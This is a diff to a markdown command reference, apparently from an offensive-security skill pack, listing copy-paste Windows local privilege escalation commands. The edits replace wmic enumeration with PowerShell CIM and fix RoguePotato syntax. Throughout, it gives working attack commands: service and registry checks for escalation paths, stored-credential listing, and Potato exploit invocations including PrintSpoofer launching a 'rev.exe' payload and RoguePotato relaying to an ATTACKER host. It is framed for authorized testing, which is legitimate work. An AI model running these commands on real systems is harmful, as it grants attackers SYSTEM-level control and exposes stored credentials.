@@ -1,6 +1,6 @@
 # Windows Privesc Command Arsenal — `godmode-windows-privesc`
 
-Exhaustive, copy-paste command set for authorized local privilege escalation on Windows. Pick by the privilege/primitive you found during enumeration; each block notes when/why it works and what it leaves behind. `SKILL.md` carries the curated subset and the decision tree — this file is the long tail. **Check `whoami /priv` before dropping Potato tooling, restore every service/registry/binary you change, and verify any kernel CVE against `systeminfo` hotfixes + the MSRC advisory before firing.**
+Full copy-paste command set for authorized local privilege escalation on Windows. Pick by the privilege/primitive you found during enumeration; each block notes when/why it works and what it leaves behind. `SKILL.md` carries the curated subset and the decision tree — this file is the long tail. **Check `whoami /priv` before dropping Potato tooling, restore every service/registry/binary you change, and verify any kernel CVE against `systeminfo` hotfixes + the MSRC advisory before firing.**
 
 Legend: `<svc>` = service name; `<NT>` = NTLM hash; replace paths/names as noted. `:: ` = cmd comment; `#` = PowerShell comment.
 
@@ -22,8 +22,13 @@ whoami /all
 
 :: host + patch context
 systeminfo                                 :: OS build + installed hotfixes (patch gap for kernel CVEs)
-hostname & ver & wmic os get Caption,Version,BuildNumber,OSArchitecture
-wmic qfe get HotFixID,InstalledOn          :: patch list (feed to Watson/wesng)
+hostname & ver
+:: NOTE: wmic is deprecated and removed/off by default on Windows 11 24H2+ (KB5067470, now a Feature on Demand).
+:: Use PowerShell CIM instead where wmic is absent:
+::   Get-CimInstance Win32_OperatingSystem | Select Caption,Version,BuildNumber,OSArchitecture
+::   Get-CimInstance Win32_QuickFixEngineering | Select HotFixID,InstalledOn   (feed to Watson/wesng)
+wmic os get Caption,Version,BuildNumber,OSArchitecture   :: (legacy; only where wmic FoD still installed)
+wmic qfe get HotFixID,InstalledOn                        :: patch list (legacy wmic)
 echo %PROCESSOR_ARCHITECTURE%
 ```
 
@@ -51,8 +56,8 @@ accesschk.exe /accepteula -uwqs "Users" c:\*.*                 :: writable files
 
 ```cmd
 systeminfo                                   :: OS build + hotfixes
-wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\\"
-sc qc <svc>                                  :: binary path + start account (LocalSystem?)
+Get-CimInstance Win32_Service | ? StartMode -eq Auto | Select Name,DisplayName,PathName,StartName  :: CIM (wmic gone on 24H2+)
+sc qc <svc>                                  :: binary path + start account (LocalSystem?) — built-in, always present
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 cmdkey /list                                 :: stored runas /savecred credentials
@@ -85,7 +90,7 @@ PrintSpoofer.exe -c "C:\windows\temp\rev.exe"
 :: JuicyPotatoNG
 JuicyPotatoNG.exe -t * -p "C:\windows\system32\cmd.exe" -a "/c whoami"
 :: RoguePotato (needs attacker relay on 135 → 9999)
-RoguePotato.exe -r ATTACKER -c "{CLSID}" -l 9999
+RoguePotato.exe -r ATTACKER -e "C:\windows\system32\cmd.exe" -l 9999   :: -e is required; -c {CLSID} optional
 :: DCOMPotato — ships two variants (PrintNotify / McpManagementService objects)
 PrintNotifyPotato.exe whoami
 ```
